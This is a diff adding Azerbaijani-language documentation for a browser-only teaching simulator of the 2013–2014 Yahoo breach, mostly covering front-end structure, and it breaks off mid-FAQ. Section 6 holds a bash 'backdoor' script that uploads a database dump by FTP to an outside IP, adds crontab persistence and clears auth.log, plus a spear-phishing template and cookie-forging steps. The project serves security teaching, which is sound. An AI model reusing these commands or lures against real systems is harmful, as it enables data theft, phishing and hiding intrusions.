@@ -1,0 +1,1275 @@
+# Yahoo Məlumat Sızıntısı Simulyasyon Platformu - Tam Layihə Dokumentasiyası
+
+***
+
+## 📋 MÜNDƏRİCAT
+
+1. [Layihəyə Ümumi Baxış](#1-layihəyə-ümumi-baxış)
+2. [Texniki Spesifikasiyalar](#2-texniki-spesifikasiyalar)
+3. [Layihə Strukturu](#3-layihə-strukturu)
+4. [Quraşdırma Təlimatları](#4-quraşdırma-təlimatları)
+5. [Komponent Təsvirləri](#5-komponent-təsvirləri)
+6. [Simulyasiya Modulları](#6-simulyasiya-modulları)
+7. [İstifadəçi İnterfeysi](#7-istifadəçi-interfeysi)
+8. [Kod Strukturu və Arxitektura](#8-kod-strukturu-və-arxitektura)
+9. [Testləmə və Debug](#9-testləmə-və-debug)
+10. [Genişləndirmə İmkanları](#10-genişləndirmə-imkanları)
+11. [Təhlükəsizlik və Etik Qeydlər](#11-təhlükəsizlik-və-etik-qeydlər)
+12. [Tez-Tez Verilən Suallar](#12-tez-tez-verilən-suallar)
+
+***
+
+## 1. LAYIHƏYƏ ÜMUMİ BAXIŞ
+
+### 1.1 Layihənin Məqsədi
+
+Bu layihə **2013-2014-cü illərdə Yahoo-ya qarşı həyata keçirilmiş tarixdəki ən böyük məlumat sızıntısının texniki təhlilini** təqdim edən interaktiv təhsil platformasıdır. Platform üç əsas hücum vektorunu simulyasiya edir:
+
+- **Forged Cookie Attack** - Saxta çərəzlər vasitəsilə parolsuz giriş
+- **Spear-Phishing Attack** - Sosial mühəndislik ilə admin identifikasiyasının oğurlanması  
+- **Backdoor Installation** - FTP backdoor vasitəsilə məlumat bazasının ötürülməsi
+
+### 1.2 Hədəf Auditoriya
+
+- Kibertəhlükəsizlik tələbələri və tədqiqatçılar
+- İnformasiya təhlükəsizliyi mütəxəssisləri
+- Penetrasiya test üzrə təlimçilər
+- Universitet müəllimləri (təhsil məqsədli)
+
+### 1.3 Xüsusiyyətlər
+
+✅ **Tamamilə lokal işləyir** - İnternet bağlantısı tələb olunmur  
+✅ **Backend-siz** - Yalnız HTML/CSS/JavaScript  
+✅ **İnteraktiv simulyasiya** - Real-time terminal və UI animasiyaları  
+✅ **Təhsil məqsədli** - Bütün məlumatlar saxta və təhlükəsizdir  
+✅ **Responsive dizayn** - Desktop və tablet uyğunluğu  
+✅ **Azərbaycan və İngilis dil dəstəyi**
+
+***
+
+## 2. TEXNİKİ SPESİFİKASİYALAR
+
+### 2.1 Texnologiya Stack
+
+```
+Frontend Framework:    Vanilla JavaScript (ES6+)
+Markup Language:       HTML5
+Styling:              CSS3 (Flexbox, Grid, Animations)
+Dependencies:         Yox (Pure JavaScript)
+Browser Support:      Chrome 90+, Firefox 88+, Safari 14+, Edge 90+
+Minimum Screen:       1280x720px (Laptop/Desktop)
+```
+
+### 2.2 Sistem Tələbləri
+
+| Komponent | Minimum | Tövsiyə Edilən |
+|-----------|---------|----------------|
+| **CPU** | Dual-core 1.5 GHz | Quad-core 2.0 GHz+ |
+| **RAM** | 2 GB | 4 GB+ |
+| **Browser** | Chrome 90+ | Chrome/Firefox son versiya |
+| **Ekran** | 1280x720 | 1920x1080 |
+| **Disk Space** | 5 MB | 10 MB |
+
+### 2.3 Performans Göstəriciləri
+
+- **İlkin yükləmə vaxtı:** < 2 saniyə
+- **Səhifə ölçüsü:** ~ 150 KB (CSS + JS)
+- **Animasiya FPS:** 60 FPS
+- **Responsive breakpoints:** 1280px, 1024px, 768px
+
+***
+
+## 3. LAYIHƏ STRUKTURU
+
+### 3.1 Qovluq Strukturu
+
+```
+yahoo-breach-simulator/
+│
+├── index.html                          # Ana landing səhifə
+│
+├── css/                                # Stil faylları
+│   ├── main.css                        # Ümumi stiller (reset, layout, utilities)
+│   ├── yahoo-theme.css                 # Yahoo branding və rənglər
+│   └── terminal.css                    # Terminal simulyasiya stilləri
+│
+├── js/                                 # JavaScript modulları
+│   ├── main.js                         # Ana səhifə funksionallığı
+│   ├── forged-cookie.js                # Cookie attack məntiq
+│   ├── spear-phishing.js               # Phishing attack məntiq
+│   └── backdoor.js                     # Backdoor attack məntiq
+│
+├── pages/                              # Alt səhifələr
+│   ├── cookie-attack.html              # Forged cookie simulyasiyası
+│   ├── phishing-attack.html            # Spear-phishing simulyasiyası
+│   └── backdoor-attack.html            # Backdoor simulyasiyası
+│
+├── assets/                             # Statik resurslar
+│   ├── images/                         # Şəkil və ikonlar
+│   │   ├── yahoo-logo.png              # Yahoo loqosu
+│   │   ├── favicon.ico                 # Browser icon
+│   │   └── attack-icons/               # Hücum tip ikonları
+│   │       ├── cookie-icon.svg
+│   │       ├── phishing-icon.svg
+│   │       └── backdoor-icon.svg
+│   │
+│   └── data/                           # Saxta məlumatlar
+│       └── fake-users.json             # Simulyasiya üçün user data
+│
+├── docs/                               # Dokumentasiya (bu fayl)
+│   ├── PROJECT_DOCUMENTATION.md        # Bu sənəd
+│   ├── TECHNICAL_ANALYSIS.md           # Yahoo breach texniki təhlil
+│   └── USER_GUIDE.md                   # İstifadəçi təlimatı
+│
+├── screenshots/                        # Ekran görüntüləri (təqdimat üçün)
+│   ├── homepage.png
+│   ├── cookie-attack.png
+│   ├── phishing-attack.png
+│   └── backdoor-attack.png
+│
+├── README.md                           # Qısa layihə təsviri
+└── LICENSE.txt                         # Lisenziya (MIT)
+```
+
+### 3.2 Fayl Ölçüləri
+
+```
+index.html              ~12 KB
+css/main.css            ~8 KB
+css/yahoo-theme.css     ~3 KB
+css/terminal.css        ~5 KB
+js/main.js              ~2 KB
+js/forged-cookie.js     ~4 KB
+js/spear-phishing.js    ~3 KB
+js/backdoor.js          ~6 KB
+pages/*.html            ~15 KB (hər biri)
+assets/data/*.json      ~2 KB
+Total:                  ~150 KB
+```
+
+***
+
+## 4. QURAŞDIRMA TƏLİMATLARI
+
+### 4.1 Metod 1: Sadə Quraşdırma (Tövsiyə Edilir)
+
+#### Addım 1: Layihə Qovluğunu Yaratmaq
+
+```bash
+# Terminal və ya Command Prompt-da:
+mkdir yahoo-breach-simulator
+cd yahoo-breach-simulator
+```
+
+#### Addım 2: Strukturu Yaratmaq
+
+```bash
+# Windows (CMD)
+mkdir css js pages assets assets\images assets\data docs screenshots
+
+# Linux/Mac (Terminal)
+mkdir -p css js pages assets/images assets/data docs screenshots
+```
+
+#### Addım 3: Faylları Kopyalamaq
+
+Bu dokumentasiyada verilmiş bütün kod bloklarını müvafiq fayllara kopyalayın:
+
+1. **index.html** - Ana səhifə kodu
+2. **css/** qovluğuna 3 CSS faylı
+3. **js/** qovluğuna 4 JavaScript faylı
+4. **pages/** qovluğuna 3 HTML faylı
+5. **assets/data/** qovluğuna JSON faylı
+
+#### Addım 4: Logo Əlavə Etmək
+
+Yahoo loqosunu `assets/images/yahoo-logo.png` kimi saxlayın.  
+Mənbə: Google Images ("yahoo logo png transparent")
+
+#### Addım 5: Browserdə Açmaq
+
+```bash
+# Sadəcə index.html faylını iki dəfə klikləyin
+# və ya Python HTTP server istifadə edin:
+
+# Python 3
+python -m http.server 8000
+
+# Sonra brauzerdə açın:
+http://localhost:8000
+```
+
+### 4.2 Metod 2: Git ilə Quraşdırma
+
+```bash
+# Repository yaradın (əgər GitHub-da hostlasanız)
+git clone https://github.com/yourusername/yahoo-breach-simulator.git
+cd yahoo-breach-simulator
+
+# Browserdə açın
+python -m http.server 8000
+```
+
+### 4.3 Metod 3: VSCode ilə İnkişaf
+
+```bash
+# VSCode extension yükləyin: "Live Server"
+# Layihə qovluğunu VSCode-da açın
+# index.html-ə sağ klik → "Open with Live Server"
+```
+
+### 4.4 Quraşdırma Problemləri və Həlli
+
+| Problem | Həll |
+|---------|------|
+| **Şəkillər görünmür** | `assets/images/` path-i yoxlayın |
+| **CSS yüklənmir** | Fayl yollarının düzgünlüyünü yoxlayın (`../css/`) |
+| **JavaScript işləmir** | Browser console-da error yoxlayın (F12) |
+| **Animasiyalar yavaşdır** | Hardware acceleration aktiv edin |
+
+***
+
+## 5. KOMPONENT TƏSVİRLƏRİ
+
+### 5.1 Ana Səhifə (index.html)
+
+**Məqsəd:** İstifadəçini qarşılamaq və 3 hücum tipindən birini seçməyə yönləndirmək.
+
+**Əsas Elementlər:**
+
+```html
+1. Warning Banner ⚠️)
+   - Təhsil məqsədli xəbərdarlıq
+   - Fixed position, yuxarıda
+   - Qırmızı rəng (#ff4444)
+
+2. Header Section
+   - Yahoo loqosu
+   - Başlıq və subtitle
+   - Mərkəzləşdirilmiş layout
+
+3. Attack Grid (3 kart)
+   - Forged Cookie kartı
+   - Spear-Phishing kartı
+   - Backdoor kartı
+   
+4. Footer Disclaimer
+   - Qanuni xəbərdarlıq
+   - Sarı xəbərdarlıq rəngi (#fff3cd)
+```
+
+**Əsas CSS Class-ları:**
+
+```css
+.warning-banner      → Üst xəbərdarlıq
+.container           → Əsas konteyner (max-width: 1200px)
+.yahoo-header        → Header section
+.attack-grid         → 3 sütunlu grid layout
+.attack-card         → Hər bir hücum kartı
+.attack-btn          → CTA düymələri
+.disclaimer          → Alt xəbərdarlıq
+```
+
+### 5.2 CSS Strukturu
+
+#### main.css - Ümumi Stiller
+
+```css
+Təşkil Edilmə:
+├── CSS Reset (*, box-sizing)
+├── Body və Background
+├── Container və Layout
+├── Grid Sistemləri
+├── Button Stilləri
+├── Typography
+└── Utility Classes
+```
+
+**Əsas Rəng Paleti:**
+
+```css
+Primary:       #400090 (Yahoo purple)
+Secondary:     #667eea (Gradient start)
+Accent:        #764ba2 (Gradient end)
+Success:       #27ae60
+Warning:       #ffc107
+Danger:        #e74c3c
+Background:    #1e3c72 → #2a5298 (gradient)
+```
+
+#### yahoo-theme.css - Branding
+
+Yahoo-spesifik stiller və brand identikliyi.
+
+#### terminal.css - Terminal Simulyasiyası
+
+```css
+Terminal Komponentləri:
+├── .terminal-container   → Əsas terminal wrapper
+├── .terminal-header      → MacOS-style header (qırmızı/sarı/yaşıl)
+├── .terminal-body        → Qara arxaplan, yaşıl mətn
+├── .terminal-line        → Hər bir komanda sətr
+├── .prompt               → Bash prompt (user@host:~$)
+├── .terminal-output      → Komanda nəticələri
+└── .cursor-blink         → Yanıb-sönən cursor animasiyası
+```
+
+### 5.3 JavaScript Modulları
+
+#### main.js - Ana Səhifə
+
+```javascript
+Funksiyalar:
+- Səhifə yükləmə animasiyaları
+- Kart hover effektləri
+- Navigation idarəetməsi
+- Responsive menu (əgər əlavə olunsa)
+```
+
+#### forged-cookie.js - Cookie Attack
+
+```javascript
+Əsas Funksiyalar:
+
+1. nextStep(step)
+   - Simulyasiyanın addımlarını idarə edir
+   - Progress indicator-ləri yeniləyir
+   - Content area-nı dəyişdirir
+   
+2. showAdminPanel()
+   - Admin panelini göstərir
+   - Saxta user məlumatlarını render edir
+   - Success mesajını göstərir
+
+Data Strukturu:
+- steps object (2-4): Hər addımın content-i
+- currentStep: Hazırkı addım nömrəsi
+```
+
+#### spear-phishing.js - Phishing Attack
+
+```javascript
+Əsas Funksiyalar:
+
+1. sendPhishingEmail()
+   - Email göndərmə animasiyası
+   - Progress update (step 1→2)
+   - Victim response göstərir (2s delay)
+   
+2. showStolenData()
+   - Oğurlanmış credentials göstərir
+   - Progress update (step 2→3)
+   - JSON format məlumat display
+
+Timing:
+- Email göndərmə: 1.5s
+- Victim cavabı: 2s
+- Data theft: 1.5s
+```
+
+#### backdoor.js - Backdoor Attack
+
+```javascript
+Əsas Funksiyalar:
+
+1. startBackdoorSimulation()
+   - Terminal komandalarını sıra ilə göstərir
+   - Speed control (1-5 range)
+   - Auto-scroll
+   
+2. Command Array Strukturu:
+   commands = [
+     { type: 'command', text: '...' },
+     { type: 'output', text: '...', style: 'success/warning' }
+   ]
+
+Features:
+- 25+ terminal komandası
+- Real-time typing effect
+- Color-coded output (success/warning/error)
+- Database preview sonunda
+```
+
+***
+
+## 6. SİMULYASİYA MODULLARI
+
+### 6.1 Modul 1: Forged Cookie Attack
+
+#### Simulyasiya Axını
+
+```
+ADDIM 1: Cookie Intercepti
+├── Normal user cookie göstərilir
+├── HTTP header visualization
+└── Button: "Növbəti Addım"
+
+ADDIM 2: Cookie Analizi
+├── Cookie strukturunun decode edilməsi
+├── MD5 zəifliyinin izahı
+├── User ID və signature göstərilir
+└── Button: "Növbəti Addım"
+
+ADDIM 3: Saxta Cookie Yaratma
+├── Admin ID selection (ID=1)
+├── Saxta signature generasiya kodu
+├── Forged cookie display (qırmızı)
+└── Button: "Admin Hesabına Gir"
+
+ADDIM 4: Admin Panel
+├── Success mesajı (yaşıl)
+├── Admin dashboard interface
+├── Saxta user list (5 user)
+└── Hücumun təsiri statistikası
+```
+
+#### Əsas Texniki Məlumatlar
+
+```javascript
+// Cookie Format
+Y=v=1&n={USER_ID}&l={LOCALE}&s={MD5_SIGNATURE}
+
+// Zəiflik
+signature = MD5(user_id + timestamp + SECRET_KEY)
+// MD5 artıq 2013-də təhlükəsiz deyil!
+
+// Haker əməliyyatı
+SECRET_KEY = "yahoo_secret_2014" // Oğurlanıb
+ADMIN_ID = 1                     // Ilk hesab admin
+forged_signature = MD5(1 + timestamp + SECRET_KEY)
+```
+
+### 6.2 Modul 2: Spear-Phishing Attack
+
+#### Simulyasiya Axını
+
+```
+ADDIM 1: Phishing Email Hazırlanması
+├── Gmail interface (red header)
+├── Saxta göndərən: security-team@yahooo-security.com
+├── Hədəf: michael.adams@yahoo-inc.com
+├── Mövzu: "URGENT: Critical Security Breach"
+├── Saxta link: https://yahooo-security.com/verify-admin
+└── Button: "Phishing Email Göndər"
+
+ADDIM 2: Qurban Cavabı
+├── 3 dəqiqə gecikmə simulyasiyası
+├── Qurbanın mesajı: "Linkdən daxil oldum"
+├── Arka planda oğurlanan məlumatlar
+└── Button: "Oğurlanmış Məlumatları Göstər"
+
+ADDIM 3: Stolen Credentials
+├── JSON format admin credentials
+├── Username, password, 2FA, VPN token
+├── Sonrakı hücum addımları
+└── Real hadisə ilə əlaqə
+```
+
+#### Sosial Mühəndislik Taktikalar
+
+```
+1. Urgency (Təcililik)
+   - "2 saat ərzində blok ediləcək"
+   - Qırmızı rəng və ⚠️ emojilər
+   
+2. Authority (Avtoritet)
+   - "Yahoo Security Team"
+   - Internal ID nömrəsi (SEC-2014-0847)
+   
+3. Fear (Qorxu)
+   - "SİZİN HESABINIZ RİSK ALTINDADİR"
+   - "Kritik təhlükəsizlik pozuntusu"
+   
+4. Legitimacy Illusion (Legitimlik illüziyası)
+   - Peşəkar email formatı
+   - Texniki terminologiya
+   - Domen adı oxşarlığı (yahooo)
+```
+
+### 6.3 Modul 3: Backdoor Installation
+
+#### Simulyasiya Axını
+
+```
+TERMINAL AÇILIŞ
+├── SSH connection banner
+├── Welcome message
+└── Cursor blink animasiyası
+
+KOMANDA SİRASI (25 komanda)
+├── 1-3:   Authentication və sistem info
+├── 4-6:   Database discovery (ls -la)
+├── 7-9:   Data preview (SQL dump)
+├── 10-12: Backdoor download (wget)
+├── 13-16: Backdoor content display
+├── 17-19: Backdoor execution
+├── 20-22: FTP upload progress
+├── 23-24: Persistence (crontab)
+└── 25:    Log cleaning
+
+SONUÇ EKRANİ
+├── Database preview table
+├── Statistics (3B users, 2.8TB, 48h)
+├── Attack impact summary
+└── Real hadisə ilə müqayisə
+```
+
+#### Backdoor Kod Strukturu
+
+```bash
+#!/bin/bash
+# FTP Backdoor Script
+
+# Configuration
+FTP_SERVER="185.123.45.67"
+FTP_USER="data_exfil"
+DATA_PATH="/var/yahoo/database/"
+
+# Exfiltration
+ftp -n $FTP_SERVER <<EOF
+user $FTP_USER $FTP_PASS
+binary
+put $DATA_PATH/users_full_backup.sql
+bye
+EOF
+
+# Persistence
+(crontab -l; echo "0 3 * * * /tmp/backdoor.sh") | crontab -
+
+# Cover tracks
+echo "" > /var/log/auth.log
+```
+
+***
+
+## 7. İSTİFADƏÇİ İNTERFEYSİ
+
+### 7.1 Dizayn Prinsipl əri
+
+1. **Minimalizm:** Təmiz, sadə interface - diqqət yayındırıcı elementlər yoxdur
+2. **Tutarlılık:** Bütün səhifələrdə eyni dizayn dili
+3. **Vizual Hierarchy:** Başlıqlar → Məlumat → Əməliyyat düymələri
+4. **Rəng Kodlaşdırma:** 
+   - Yaşıl = Uğurlu əməliyyat
+   - Qırmızı = Təhlükə/xəbərdarlıq
+   - Sarı = Diqqət tələb edir
+   - Mavi = İnformasiya
+
+### 7.2 Responsive Breakpoints
+
+```css
+/* Desktop (default) */
+@media (min-width: 1280px) {
+    .attack-grid { grid-template-columns: repeat(3, 1fr); }
+}
+
+/* Laptop */
+@media (max-width: 1279px) and (min-width: 1024px) {
+    .attack-grid { grid-template-columns: repeat(2, 1fr); }
+    .container { max-width: 1000px; }
+}
+
+/* Tablet */
+@media (max-width: 1023px) {
+    .attack-grid { grid-template-columns: 1fr; }
+    .terminal-body { font-size: 12px; }
+}
+```
+
+### 7.3 Animasiyalar
+
+```css
+/* Card hover */
+.attack-card {
+    transition: transform 0.3s ease;
+}
+.attack-card:hover {
+    transform: translateY(-10px);
+}
+
+/* Button hover */
+.attack-btn {
+    transition: all 0.3s ease;
+}
+.attack-btn:hover {
+    transform: scale(1.05);
+}
+
+/* Cursor blink */
+@keyframes blink {
+    0%, 49% { opacity: 1; }
+    50%, 100% { opacity: 0; }
+}
+.cursor-blink {
+    animation: blink 1s infinite;
+}
+
+/* Fade in */
+@keyframes fadeIn {
+    from { opacity: 0; transform: translateY(20px); }
+    to { opacity: 1; transform: translateY(0); }
+}
+```
+
+### 7.4 Accessibility (A11y)
+
+```html
+<!-- Semantic HTML -->
+<header>, <main>, <section>, <article>, <footer>
+
+<!-- ARIA labels -->
+<button aria-label="Start Forged Cookie Simulation">
+
+<!-- Keyboard navigation -->
+tabindex="0" on interactive elements
+
+<!-- Color contrast -->
+Minimum 4.5:1 ratio (WCAG AA standard)
+
+<!-- Alt texts -->
+<img src="logo.png" alt="Yahoo Logo">
+```
+
+***
+
+## 8. KOD STRUKTURU VƏ ARXİTEKTURA
+
+### 8.1 Code Organization
+
+```javascript
+// Modular JavaScript Pattern
+(function() {
+    'use strict';
+    
+    // Private variables
+    let currentStep = 1;
+    const maxSteps = 4;
+    
+    // Private functions
+    function updateProgress() { ... }
+    function validateInput() { ... }
+    
+    // Public API
+    window.SimulationModule = {
+        init: function() { ... },
+        nextStep: function(step) { ... },
+        reset: function() { ... }
+    };
+})();
+```
+
+### 8.2 Naming Conventions
+
+```javascript
+// Variables: camelCase
+let currentStep = 1;
+let isRunning = false;
+
+// Constants: UPPER_SNAKE_CASE
+const MAX_USERS = 100;
+const API_ENDPOINT = '/api/data';
+
+// Functions: camelCase + verb
+function startSimulation() { ... }
+function showResults() { ... }
+
+// Classes: PascalCase
+class AttackSimulator { ... }
+
+// CSS Classes: kebab-case
+.attack-card
+.terminal-body
+.success-message
+```
+
+### 8.3 Error Handling
+
+```javascript
+// Try-catch blokları
+function loadData() {
+    try {
+        const data = JSON.parse(jsonString);
+        return data;
+    } catch (error) {
+        console.error('JSON parse error:', error);
+        showErrorMessage('Məlumat yükləmə xətası');
+        return null;
+    }
+}
+
+// Validation
+function validateEmail(email) {
+    const regex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    if (!regex.test(email)) {
+        showWarning('Email formatı yanlışdır');
+        return false;
+    }
+    return true;
+}
+```
+
+### 8.4 Performance Optimizasiyaları
+
+```javascript
+// 1. Event Delegation
+document.querySelector('.attack-grid').addEventListener('click', (e) => {
+    if (e.target.classList.contains('attack-btn')) {
+        handleAttackStart(e.target.dataset.type);
+    }
+});
+
+// 2. Debouncing (input events)
+function debounce(func, wait) {
+    let timeout;
+    return function executedFunction(...args) {
+        clearTimeout(timeout);
+        timeout = setTimeout(() => func(...args), wait);
+    };
+}
+
+// 3. RequestAnimationFrame (animations)
+function animateProgress(progress) {
+    requestAnimationFrame(() => {
+        progressBar.style.width = progress + '%';
+    });
+}
+
+// 4. CSS Animations üstünlük verilir
+/* JavaScript yerinə CSS */
+.element {
+    transition: transform 0.3s ease;
+}
+```
+
+***
+
+## 9. TESTLƏMƏ VƏ DEBUG
+
+### 9.1 Browser Testing Checklist
+
+```
+☐ Chrome (latest)
+  ├── Desktop view
+  ├── Responsive mode (F12 → Toggle device)
+  └── Console errors yoxlanışı
+
+☐ Firefox (latest)
+  ├── Desktop view
+  └── Developer tools check
+
+☐ Safari (macOS/iOS)
+  └── WebKit compatibility
+
+☐ Edge (latest)
+  └── Chromium-based compatibility
+```
+
+### 9.2 Debug Təlimatları
+
+#### Console Logging
+
+```javascript
+// Development mode
+const DEBUG = true;
+
+function log(message, data) {
+    if (DEBUG) {
+        console.log(`[DEBUG] ${message}`, data);
+    }
+}
+
+// İstifadə
+log('Simulation started', { step: currentStep });
+```
+
+#### Browser DevTools İstifadəsi
+
+```
+1. Elements Tab (HTML/CSS debug)
+   - Element inspect (Right click → Inspect)
+   - Style modifications real-time
+   - Layout debugging (Box model)
+
+2. Console Tab (JavaScript errors)
+   - Error messages
+   - console.log outputs
+   - JavaScript execution
+
+3. Network Tab (Resource loading)
+   - CSS/JS file loading yoxlanışı
+   - 404 errors axtarışı
+
+4. Performance Tab
+   - Animation performance
+   - FPS monitoring
+   - Memory usage
+```
+
+### 9.3 Ümumi Problemlər və Həlli
+
+| Problem | Səbəb | Həll |
+|---------|-------|------|
+| **CSS yüklənmir** | Yanlış fayl yolu | `href="../css/main.css"` yoxlayın |
+| **JS işləmir** | Syntax error | Console-da error-lara baxın |
+| **Animasiya lag edir** | Heavy DOM manipulation | RequestAnimationFrame istifadə edin |
+| **Images 404** | Yanlış path | Developer tools Network tab-da yoxlayın |
+| **Terminal slow** | Sürətli interval | Speed control artırın (1-5) |
+
+### 9.4 Testing Ssenariləri
+
+```javascript
+// Test Case 1: Cookie Attack
+1. Ana səhifədən "Forged Cookie" seçin
+2. Hər addımı ardıcıl keçin (1→2→3→4)
+3. Admin panel görünməlidir
+4. User list render olmalıdır
+5. Geri düyməsi işləməlidir
+
+// Test Case 2: Phishing Attack
+1. "Spear-Phishing" seçin
+2. Email göndərin
+3. Victim response gözləyin (2s)
+4. Stolen data göstərin
+5. JSON format düzgün olmalıdır
+
+// Test Case 3: Backdoor Attack
+1. "Backdoor" seçin
+2. "Enter" basaraq başladın
+3. Terminal komandaları sıra ilə
+4. Speed control test edin (1-5)
+5. Database preview sonunda
+```
+
+***
+
+## 10. GENİŞLƏNDİRMƏ İMKANLARI
+
+### 10.1 Yeni Hücum Modulunun Əlavə Edilməsi
+
+```javascript
+// 1. Yeni HTML səhifə yaradın
+pages/new-attack.html
+
+// 2. Yeni JS modul
+js/new-attack.js
+
+// 3. index.html-ə kart əlavə edin
+<div class="attack-card">
+    <h2>Yeni Hücum</h2>
+    <button onclick="location.href='pages/new-attack.html'">
+        Simulyasiya Başlat
+    </button>
+</div>
+
+// 4. Simulyasiya məntiqini yazın
+function startNewAttack() {
+    // Implementation
+}
+```
+
+### 10.2 Multi-language Dəstəyi
+
+```javascript
+// i18n.js (translation file)
+const translations = {
+    az: {
+        'attack.cookie.title': 'Forged Cookie Hücumu',
+        'attack.cookie.desc': 'Saxta çərəzlər yaratma...',
+        'button.start': 'Simulyasiya Başlat'
+    },
+    en: {
+        'attack.cookie.title': 'Forged Cookie Attack',
+        'attack.cookie.desc': 'Creating forged cookies...',
+        'button.start': 'Start Simulation'
+    },
+    tr: {
+        'attack.cookie.title': 'Sahte Cookie Saldırısı',
+        'attack.cookie.desc': 'Sahte çerezler oluşturma...',
+        'button.start': 'Simülasyonu Başlat'
+    }
+};
+
+// Translation function
+function t(key, lang = 'az') {
+    return translations[lang][key] || key;
+}
+
+// İstifadə
+document.querySelector('.title').textContent = t('attack.cookie.title', currentLang);
+```
+
+### 10.3 Backend Əlavə Edilməsi (Opsional)
+
+```javascript
+// Node.js + Express backend əlavə etmək üçün:
+
+// 1. package.json yaradın
+{
+    "dependencies": {
+        "express": "^4.18.0",
+        "cors": "^2.8.5"
+    }
+}
+
+// 2. server.js
+const express = require('express');
+const app = express();
+
+app.use(express.static('public'));
+app.use(express.json());
+
+// API endpoint - user data
+app.get('/api/users', (req, res) => {
+    res.json(fakeUsers);
+});
+
+// Attack log endpoint
+app.post('/api/log-attack', (req, res) => {
+    console.log('Attack logged:', req.body);
+    res.json({ success: true });
+});
+
+app.listen(3000, () => {
+    console.log('Server running on http://localhost:3000');
+});
+
+// 3. Frontend-dən çağırış
+fetch('/api/users')
+    .then(res => res.json())
+    .then(data => console.log(data));
+```
+
+### 10.4 Analytics Əlavə Edilməsi
+
+```javascript
+// Google Analytics 4 tracking
+function trackAttackStart(attackType) {
+    gtag('event', 'attack_simulation_start', {
+        'attack_type': attackType,
+        'timestamp': new Date().toISOString()
+    });
+}
+
+// Custom event tracking
+function trackStep(attackType, stepNumber) {
+    gtag('event', 'simulation_step', {
+        'attack_type': attackType,
+        'step': stepNumber
+    });
+}
+
+// Usage
+trackAttackStart('forged-cookie');
+trackStep('forged-cookie', 2);
+```
+
+### 10.5 Quiz/Test Modulu
+
+```javascript
+// Quiz integration idea
+const quizQuestions = [
+    {
+        question: 'MD5 nəyə görə təhlükəsiz deyil?',
+        options: [
+            'Çox yavaşdır',
+            'Collision attacks-a həssasdır',
+            'Çox pahalıdır',
+            'Hökumət tərəfindən qadağandır'
+        ],
+        correct: 1,
+        explanation: 'MD5-də iki fərqli input eyni hash verə bilər (collision)'
+    },
+    // More questions...
+];
+
+function showQuiz() {
+    // Quiz UI və məntiq
+}
+```
+
+***
+
+## 11. TƏHLÜKƏSİZLİK VƏ ETİK QEYDLƏR
+
+### 11.1 QANUNI XƏBƏRDARLIQ
+
+```
+⚠️ KRİTİK XƏBƏRDARLIQ ⚠️
+
+Bu layihə YALNIZ TƏHSİL MƏQSƏDLİDİR.
+
+QADAĞAN OLUNUR:
+✗ Real sistemlərə hücum etmək
+✗ Oğurlanmış məlumatlardan istifadə
+✗ Backdoor quraşdırma cəhdləri
+✗ Phishing emailləri göndərmək
+✗ Cookie hijacking əməliyyatları
+
+Bu cür fəaliyyətlər QANUNSUZDUR və:
+- Azərbaycan Cinayət Məcəlləsi 271-272-ci maddələr
+- ABŞ Computer Fraud and Abuse Act (CFAA)
+- Avropa GDPR və NIS Directive
+
+ilə cəzalandırılır.
+
+MƏSUL İSTİFADƏ:
+✓ Yalnız təhsil və tədqiqat
+✓ İzoləolunmuş lab mühitində
+✓ Yazılı icazə ilə (penetrasiya test)
+✓ Etik hacker sertifikasiyası altında
+```
+
+### 11.2 Təhlükəsizlik Best Practices
+
+```javascript
+// 1. Heç bir real məlumat saxlamayın
+const FAKE_DATA_ONLY = true;
+
+// 2. External API çağırışı etməyin
+// Bad:
+fetch('https://real-api.com/users')
+
+// Good:
+const fakeUsers = require('./assets/data/fake-users.json');
+
+// 3. Məlumat bazasına qoşulmayın
+// Bad:
+const db = mysql.createConnection({ host: 'localhost' });
+
+// Good:
+// Yalnız lokal JSON fayllar
+
+// 4. Real credentials istifadə etməyin
+// Bad:
+const password = "MyRealPassword123";
+
+// Good:
+const password = "FakeDemo2024!"; // Dummy data
+```
+
+### 11.3 Responsible Disclosure
+
+Əgər layihədə real təhlükəsizlik zəifliyi tapsanız:
+
+```
+1. Dərhal məlumat verməyin (publicly)
+2. Layihə sahibinə şəxsi mesaj göndərin
+3. 90 gün disclosure policy gözləyin
+4. Patch/fix yayınlanandan sonra açıqlayın
+```
+
+### 11.4 Educational Use Guidelines
+
+```
+✅ İCƏZLİ:
+- Universitet kurs projektləri
+- Kibertəhlükəsizlik təlimi
+- Bug bounty training
+- Penetrasiya test hazırlığı
+- Sertifikasiya kursları (CEH, OSCP)
+
+❌ QADAĞAN:
+- Hacking tutorial (criminal intent)
+- Exploit kit development
+- Malware yaratma
+- Real target hədəfləmə
+- Dark web satışı
+```
+
+***
+
+## 12. TEZ-TEZ VERİLƏN SUALLAR
+
+### 12.1 Ümumi Suallar
+
+**S: Bu layihə real hücum edərmi?**  
+C: Xeyr, tamamilə simulyasiyadır. Bütün məlumatlar saxta və lokal olaraq işləyir.
+
+**S: İnternet bağlantısı lazımdırmı?**  
+C: Xeyr, layihə tamamilə offline işləyir. Bütün resurslar lokal yüklənir.
+
+**S: Hansı browserlərdə işləyir?**  
+C: Chrome 90+, Firefox 88+, Safari 14+, Edge 90+. Modern browserlərdə tam uyğundur.
+
+**S: Backend lazımdırmı?**  
+C: Xeyr, layihə pure frontend-dir (HTML/CSS/JS). Server tələb olunmur.
+
+**S: Mobil telefonlarda işləyərmi?**  
+C: Responsive dizayn var, lakin desktop/laptop üçün optimallaşdırılıb (1280px+).
+
+### 12.2 Texniki Suallar
+
+**S: Niyə Vanilla JavaScript istifadə edilib?**  
+C: 
+- Dependency-siz (React/Vue tələb olunmur)
+- Sürətli yükləmə
+- Asan başa düşülür
+- Education-friendly
+
+**S: CSS framework istifadə edə bilərəmmi (Bootstrap, Tailwind)?**  
+C: Bəli, əlavə edə bilərsiniz lakin hal-hazırda vanilla CSS istifadə edir.
+
+**S: Kodları komersiya məqsədlə istifadə edə bilərəmmi?**  
+C: MIT License altında açıq mənbədir. Qeyd: Yalnız təhsil məqsədləri üçün tövsiyə olunur.
+
+**S: Necə contribute edə bilərəm?**  
+C: GitHub repository fork edib, pull request göndərin. Issues tab-da problemlər bildir ə bilərsiniz.
+
+### 12.3 Genişləndirmə Sualları
+
+**S: Yeni hücum tipi əlavə edə bilərəmmi?**  
+C: Bəli, "Genişləndirmə İmkanları" bölməsində detal izahat var.
+
+**S: Multi-language dəstəyi necə əlavə edilir?**  
+C: i18n.js faylı və translation object ilə. Yuxarıda nümunə verilmişdir.
+
+**S: Database-ə qoşa bilərəmmi?**  
